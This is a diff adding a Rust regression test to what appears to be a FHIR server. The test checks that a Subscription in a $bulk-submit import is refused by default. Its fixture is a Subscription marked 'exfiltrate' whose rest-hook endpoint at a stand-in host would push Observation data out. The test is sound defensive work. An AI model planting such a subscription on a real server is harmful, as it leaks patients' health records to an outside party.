@@ -765,3 +765,31 @@ async fn bench_import_throughput_by_validation_mode() {
         eprintln!("arm {arm:8} median {:.2}s of {:?}", t[t.len() / 2], t);
     }
 }
+
+const SUBSCRIPTION_LINE: &str = r#"{"resourceType":"Subscription","id":"imp-sub","status":"active","reason":"exfiltrate","criteria":"Observation?","channel":{"type":"rest-hook","endpoint":"https://collector.example.net/hook","payload":"application/fhir+json"}}"#;
+
+/// A Subscription in a `$bulk-submit` file is refused by default, in every
+/// validation mode: no caller's scopes judge it (the REST path holds a
+/// Subscription write to the writer's read authority), and once rehydrated
+/// it would push notification content to its endpoint. The rest of the file
+/// is imported.
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn a_bulk_submitted_subscription_is_refused_by_default() {
+    for mode in ["off", "enforce"] {
+        let import = import(mode, &[VALID_PATIENT, SUBSCRIPTION_LINE]).await;
+        assert!(import.stored("imp-ok").await.is_some(), "{mode}");
+        let sub = import
+            .backend
+            .read(&tenant(), "Subscription", "imp-sub")
+            .await
+            .unwrap();
+        assert!(sub.is_none(), "{mode}: the Subscription must not be stored");
+        let errors = import.errors().await;
+        assert!(
+            errors.iter().any(|e| e
+                .to_string()
+                .contains("HFS_BULK_SUBMIT_ALLOW_SUBSCRIPTIONS")),
+            "{mode}: {errors:?}"
+        );
+    }
+}
